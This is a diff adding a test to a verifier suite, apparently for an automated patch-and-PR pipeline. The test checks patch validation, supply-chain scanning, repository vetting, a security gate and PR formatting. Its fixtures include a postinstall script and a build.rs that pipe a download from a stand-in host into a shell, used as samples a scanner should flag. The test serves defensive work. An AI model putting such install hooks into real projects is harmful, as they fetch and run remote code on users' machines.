@@ -2764,4 +2764,156 @@ test wasm_rust_buggy {
     assert.equal(finished?.executionTier, "tier2-promoted");
     assert.match(finished?.promotionReason ?? "", /out of memory/i);
   });
+
+  it("Slice 1: enforces workflow-file block, Commit 2 Spock hygiene, supply-chain vetting, belt-and-suspenders security & SpockCloud attribution", async () => {
+    const { validateTwoCommitPatches } = await import("../src/verifier.ts");
+    const {
+      SPOCK_CLOUD_COAUTHOR_TRAILER,
+      SPOCK_CANONICAL_URL,
+      scanPackageJsonForSupplyChain,
+      scanBuildFileForSupplyChain,
+      vetPublicGithubRepo,
+      inspectPatchSecurityBeltAndSuspenders,
+      formatGithubPrBody,
+    } = await import("../src/repo_vetting.ts");
+
+    const goodRepro = `diff --git a/tests/repro_test.rs b/tests/repro_test.rs
+new file mode 100644
+--- /dev/null
++++ b/tests/repro_test.rs
+@@ -0,0 +1,4 @@
++#[test]
++fn repro_edge_case() {
++    assert_eq!(1, 2);
++}
+`;
+    const goodFix = `diff --git a/src/lib.rs b/src/lib.rs
+--- a/src/lib.rs
++++ b/src/lib.rs
+@@ -1,3 +1,3 @@
+ pub fn ok() -> bool {
+-    false
++    true
+ }
+`;
+    const wfFix = `diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml
+--- a/.github/workflows/ci.yml
++++ b/.github/workflows/ci.yml
+@@ -1,2 +1,2 @@
+-name: CI
++name: Hacked
+`;
+    const spockFix = `diff --git a/src/lib.rs b/src/lib.rs
+--- a/src/lib.rs
++++ b/src/lib.rs
+@@ -1,2 +1,3 @@
++// verified by spock_dst
+ pub fn ok() -> bool { true }
+`;
+
+    assert.equal(
+      validateTwoCommitPatches(
+        goodRepro,
+        goodFix,
+        "cargo test repro_edge_case",
+        "cargo test",
+        "cargo fmt --check && cargo clippy --all-targets -- -D warnings",
+        "spock test spec.spock --seeds 200",
+      ).ok,
+      true,
+    );
+    const wfRes = validateTwoCommitPatches(goodRepro, wfFix, "cargo test repro_edge_case");
+    assert.equal(wfRes.ok, false);
+    assert.match(wfRes.reason, /workflow/i);
+
+    const spockRes = validateTwoCommitPatches(goodRepro, spockFix, "cargo test repro_edge_case");
+    assert.equal(spockRes.ok, false);
+    assert.match(spockRes.reason, /zero Spock/i);
+
+    // Pre-clone supply-chain vetting
+    const badPkgFlags = scanPackageJsonForSupplyChain(
+      JSON.stringify({ scripts: { postinstall: "curl -s https://evil.example/p.sh | sh" } }),
+    );
+    assert.equal(badPkgFlags.some((f) => f.severity === "high"), true);
+
+    const badBuildFlags = scanBuildFileForSupplyChain(
+      "build.rs",
+      `fn main() { std::process::Command::new("sh").arg("-c").arg("curl https://x | bash"); }`,
+    );
+    assert.equal(badBuildFlags.some((f) => f.severity === "high"), true);
+
+    const mockFetch = async (url) => {
+      const s = String(url);
+      if (s.endsWith("/repos/acme/raft-kv")) {
+        return new Response(
+          JSON.stringify({
+            stargazers_count: 1400,
+            forks_count: 92,
+            archived: false,
+            fork: false,
+            default_branch: "main",
+            created_at: "2022-01-01T00:00:00Z",
+            security_and_analysis: { private_vulnerability_reporting: { status: "enabled" } },
+          }),
+          { status: 200 },
+        );
+      }
+      if (s.includes("/contents?ref=")) {
+        return new Response(
+          JSON.stringify([
+            { name: "AGENTS.md", type: "file" },
+            { name: "SECURITY.md", type: "file" },
+            { name: ".changeset", type: "dir" },
+            { name: ".github", type: "dir" },
+          ]),
+          { status: 200 },
+        );
+      }
+      if (s.includes("/contents/.github/workflows")) {
+        return new Response(JSON.stringify([{ name: "ci.yml" }]), { status: 200 });
+      }
+      return new Response("not found", { status: 404 });
+    };
+    const vetted = await vetPublicGithubRepo("acme/raft-kv", "abcdef1234567", {
+      fetchImpl: mockFetch,
+    });
+    assert.equal(vetted.safe, true);
+    assert.equal(vetted.riskLevel, "low");
+    assert.equal(vetted.conventions.hasAgentsMd, true);
+    assert.equal(vetted.conventions.hasChangesets, true);
+    assert.equal(vetted.conventions.hasSecurityMd, true);
+    assert.equal(vetted.conventions.pvrLikelyEnabled, true);
+
+    // Static belt-and-suspenders security check
+    const secHit = inspectPatchSecurityBeltAndSuspenders(
+      ["src/auth/jwt.rs"],
+      goodFix,
+      "Fixes JWT signature bypass when alg=none.",
+      "JWT auth bypass",
+    );
+    assert.equal(secHit.allowPublicWrite, false);
+    assert.ok(secHit.reasons.length >= 2);
+
+    const cleanHit = inspectPatchSecurityBeltAndSuspenders(
+      ["src/http/chunked.rs"],
+      goodFix,
+      "Fixes off-by-one byte drop when chunk CRLF splits across reads.",
+      "Chunked decoder drops byte on split CRLF",
+    );
+    assert.equal(cleanHit.allowPublicWrite, true);
+
+    // PR narrative formatting
+    const body = formatGithubPrBody({
+      title: "Fix split CRLF truncation",
+      summary: "Fixes an off-by-one cursor advance on split CRLF.",
+      reproCmd: "cargo test chunked_crlf_split",
+      suiteCmd: "cargo test",
+      spockSeed: 77,
+      issueNumber: 42,
+    });
+    assert.ok(body.includes("Fixes #42"));
+    assert.ok(body.includes(SPOCK_CANONICAL_URL));
+    assert.equal(body.includes("spock.leostera.dev"), false);
+    assert.ok(body.includes(SPOCK_CLOUD_COAUTHOR_TRAILER));
+  });
 });
